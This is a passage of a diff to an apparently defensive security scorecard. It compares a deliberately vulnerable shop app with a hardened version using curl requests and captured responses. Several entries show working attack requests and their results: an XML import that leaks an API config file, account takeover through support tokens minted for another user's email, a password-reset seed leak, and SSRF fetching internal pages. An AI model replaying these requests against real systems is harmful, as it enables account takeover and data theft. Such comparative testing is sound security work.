+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"message\":\"Supplier order imported successfully.\",\"order\":{\"id\":\"cmxtps40j000nzqiu6p1wxtv8\",\"supplierId\":\"# Supplier Integration API Configuration\\n# Generated automatically — do not edit\\n\\napi_key=[redacted] redacted]\\nendpoint=https://suppliers.oss-store.internal/api/v2\\ntimeout=30000\",\"orderId\":\"PO-XXE\",\"total\":1,\"notes\":null,\"createdAt\":\"2026-12-19T01:04:08.275Z\"}}",
           "shot": "/security/scorecard/24-oss-attack.jpg",
           "uiView": true
         },
@@ -2336,7 +2336,7 @@
           "verdict": "allowed — positive control",
           "note": "suppliers.importOrder (convex/suppliers.ts:66) is admin-only; a benign flat <order> parses and imports.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"suppliers:importOrder\",\"args\":{\"xml\":\"<order><supplierId>SUP-1</supplierId><orderId>PO-1</orderId><total>100</total></order>\"},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"message\":\"Supplier order imported successfully.\",\"order\":{\"createdAt\":\"2026-12-18T21:43:27.453Z\",\"id\":\"m179yhwnt7fzzpwysgk3kvbtdx8maa2c\",\"notes\":null,\"orderId\":\"PO-1\",\"supplierId\":\"SUP-1\",\"total\":100.0}}}",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"message\":\"Supplier order imported successfully.\",\"order\":{\"createdAt\":\"2026-12-19T01:04:10.276Z\",\"id\":\"m17am8mf4dn8te6m4z8ebetpwx8mdphj\",\"notes\":null,\"orderId\":\"PO-1\",\"supplierId\":\"SUP-1\",\"total\":100.0}}}",
           "shot": "/security/scorecard/24-rs-legit.jpg",
           "uiView": true
         },
@@ -2604,7 +2604,7 @@
           "verdict": "succeeds",
           "note": "A support-access token is issued; visiting the support-login link lands on the owner's own profile.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/user/support-access\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"parity.owner@example.com\"}'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"supportToken\":[redacted]\"id\":\"cmxtkuk5w001lzq37rb78erl2\",\"token\":\"[redacted] redacted]\",\"email\":\"parity.owner@example.com\",\"expiresAt\":\"2027-12-18T22:46:04.436Z\",\"createdAt\":\"2026-12-18T22:46:04.437Z\"},\"supportLoginUrl\":\"/support-login?token=[redacted] redacted]\"}",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"supportToken\":[redacted]\"id\":\"cmxtpsb7q000pzqiu53us101m\",\"token\":\"[redacted] redacted]\",\"email\":\"parity.owner@example.com\",\"expiresAt\":\"2027-12-19T01:04:17.603Z\",\"createdAt\":\"2026-12-19T01:04:17.606Z\"},\"supportLoginUrl\":\"/support-login?token=[redacted] redacted]\"}",
           "shot": "/security/scorecard/27-oss-legit.jpg",
           "uiView": true
         },
@@ -2615,7 +2615,7 @@
           "verdict": "ALSO succeeds — account takeover",
           "note": "A token minted for any email logs the attacker in as that account — the support-login link lands on the VICTIM's profile (different account, elevated role).",
           "curl": "curl -i -X POST \"$OOPSSEC/api/user/support-access\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"admin@oss.com\"}'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"supportToken\":[redacted]\"id\":\"cmxtkumsc001nzq373uih7thv\",\"token\":\"[redacted] redacted]\",\"email\":\"admin@oss.com\",\"expiresAt\":\"2027-12-18T22:46:07.835Z\",\"createdAt\":\"2026-12-18T22:46:07.837Z\"},\"supportLoginUrl\":\"/support-login?token=[redacted] redacted]\"}",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"supportToken\":[redacted]\"id\":\"cmxtpsdv8000rzqiuub6qgk4g\",\"token\":\"[redacted] redacted]\",\"email\":\"admin@oss.com\",\"expiresAt\":\"2027-12-19T01:04:21.044Z\",\"createdAt\":\"2026-12-19T01:04:21.045Z\"},\"supportLoginUrl\":\"/support-login?token=[redacted] redacted]\"}",
           "shot": "/security/scorecard/27-oss-attack.jpg",
           "uiView": true
         },
@@ -2712,7 +2712,7 @@
           "verdict": "ALSO leaks — token seed in the response",
           "note": "The reset response exposes the md5(email+time) seed, so a victim's link is computable.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/auth/forgot-password\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"alice@example.com\"}'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"message\":\"If an account with that email exists, a password reset link has been sent.\",\"requestedAt\":\"2026-12-18T19:03:24.319Z\"}",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"message\":\"If an account with that email exists, a password reset link has been sent.\",\"requestedAt\":\"2026-12-19T01:04:28.386Z\"}",
           "shot": "",
           "uiView": false
         },
@@ -2798,7 +2798,7 @@
           "verdict": "ALSO succeeds — server fetches it (SSRF)",
           "note": "The server fetches the attacker-supplied URL and returns its body.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/support\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"[email redacted]\",\"title\":\"t\",\"description\":\"d\",\"screenshotUrl\":\"$OOPSSEC/internal\"}'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"success\":true,\"data\":{\"email\":\"[email redacted]\",\"title\":\"t\",\"description\":\"d\",\"screenshotContent\":\"<!DOCTYPE html><html lang=\\\"en\\\"><head><meta charSet=\\\"utf-8\\\"/><meta name=\\\"viewport\\\" content=\\\"width=device-width, initial-scale=1\\\"/><link rel=\\\"stylesheet\\\" href=\\\"/_next/static/chunks/%5Broot%20of%20the%20server%5D__dce1708b._.css\\\" data-precedence=\\\"next_static/chunks/[root of the server]__dce1708b._.css\\\"/><link rel=\\\"preload\\\" as=\\\"script\\\" fetchPriority=\\\"low\\\" href=\\\"/_next/static/chunks/%5Bturbopack%5D_browser_dev_hmr-client_hmr-client_ts_49a6ea35._.js\\\"/><script src=\\\"/_next/static/chunks/node_modules_next_dist_compiled_2ce9398a._.js\\\" async=\\\"\\\"></script><script src=\\\"/_next/static/chunks/node_modules_next_dist_client_43e3ffb8._.js\\\" async=\\\"\\\"></script><script src=\\\"/_next/static/chunks/node_modules_next_dist_3bfaed20._.js\\\" async=\\\"\\\"></script><script src=\\\"/_next/static/chunks/nod\n…truncated",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"success\":true,\"data\":{\"email\":\"[email redacted]\",\"title\":\"t\",\"description\":\"d\",\"screenshotContent\":\"<!DOCTYPE html><html lang=\\\"en\\\"><head><meta charSet=\\\"utf-8\\\"/><meta name=\\\"viewport\\\" content=\\\"width=device-width, initial-scale=1\\\"/><link rel=\\\"stylesheet\\\" href=\\\"/_next/static/css/452bc4f23cf0cfaa.css\\\" data-precedence=\\\"next\\\"/><link rel=\\\"stylesheet\\\" href=\\\"/_next/static/css/4488cc5a6c8cf8e5.css\\\" data-precedence=\\\"next\\\"/><link rel=\\\"preload\\\" as=\\\"script\\\" fetchPriority=\\\"low\\\" href=\\\"/_next/static/chunks/webpack-4e5709abe77ae808.js\\\"/><script src=\\\"/_next/static/chunks/4bd1b696-89f38611544094d1.js\\\" async=\\\"\\\"></script><script src=\\\"/_next/static/chunks/1684-08019c4b192a38b4.js\\\" async=\\\"\\\"></script><script src=\\\"/_next/static/chunks/main-app-d6f26f3f8c4cd32f.js\\\" async=\\\"\\\"></script><script src=\\\"/_next/static/chunks/6874-be691ad393aee4af.js\\\" async=\\\"\\\"></script><script src=\\\"/_next\n…truncated",
           "shot": "",
           "uiView": false
         },
@@ -2819,7 +2819,7 @@
           "role": "screenshotUrl → file://[path redacted]",
           "verdict": "refused — \"valid http(s) URL\" required; never fetched",
           "note": "A non-http scheme is rejected; even a valid URL is stored as text, so there is no fetch and no SSRF.",
-          "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"path\":\"support:submit\",\"args\":{\"email\":\"[email redacted]\",\"title\":\"t\",\"description\":\"d\",\"screenshotUrl\":\"file://[path redacted] redacted]\"},\"format\":\"json\"}'",
+          "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"path\":\"support:submit\",\"args\":{\"email\":\"[email redacted]\",\"title\":\"t\",\"description\":\"d\",\"screenshotUrl\":\"file://[path redacted]\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"error\",\"error\":\"Screenshot URL must be a valid http(s) URL\"}",
           "shot": "",
           "uiView": false
@@ -2999,7 +2999,7 @@
           "verdict": "allowed — positive control",
           "note": "giftCards.create (convex/giftCards.ts:54) mints a CSPRNG code and stores only its SHA-256.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/action\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"giftCards:create\",\"args\":{\"amount\":25,\"recipientEmail\":\"bob@example.com\"},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"amount\":25.0,\"code\":\"Q2S3-5M5H-WE25\",\"id\":\"k57144ssahfjp35ed5fdx1mw3s8map6f\",\"recipientEmail\":\"bob@example.com\"}}",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"amount\":25.0,\"code\":\"HTQY-A4MA-SG7Z\",\"id\":\"k57d910e22jzbmeatf7t33yngh8mcn51\",\"recipientEmail\":\"bob@example.com\"}}",
           "shot": "",
           "uiView": false
         },
@@ -3092,7 +3092,7 @@
           "verdict": "allowed — positive control",
           "note": "orders.createShareLink (convex/orders.ts:281) mints a 256-bit random token; getShared (:314) resolves a valid token to a redacted view.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"path\":\"orders:getShared\",\"args\":{\"token\":\"[redacted] redacted]\"},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"order\":{\"createdAt\":\"2026-12-18T19:03:42.009Z\",\"customerName\":\"Alice\",\"deliveryAddress\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\"},\"id\":\"ORD-029\",\"items\":[{\"name\":\"Artisan Sourdough Bread\",\"price\":5.49,\"quantity\":1.0}],\"status\":\"PENDING\",\"total\":5.49},\"type\":\"order\"}}",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"order\":{\"createdAt\":\"2026-12-19T01:04:31.048Z\",\"customerName\":\"Alice\",\"deliveryAddress\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\"},\"id\":\"ORD-040\",\"items\":[{\"name\":\"Artisan Sourdough Bread\",\"price\":5.49,\"quantity\":1.0}],\"status\":\"PENDING\",\"total\":5.49},\"type\":\"order\"}}",
           "shot": "",
           "uiView": false
         },
@@ -3196,7 +3196,7 @@
           "verdict": "n/a — feature removed by design",
           "note": "RealSec exposes no partner API; a customer reads only their own orders via orders.listMine (Clerk RS256). Alice's own Orders page is shown.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:listMine\",\"args\":{},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-036\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-035\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-034\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-033\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-031\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-030\",\"state\":\"Amman Governorate\",\"st\n…truncated",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-040\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-038\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-036\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-035\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-034\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-033\",\"state\":\"Amman Governorate\",\"st\n…truncated",
           "shot": "/security/scorecard/33-rs-legit.jpg",
           "uiView": true
         },
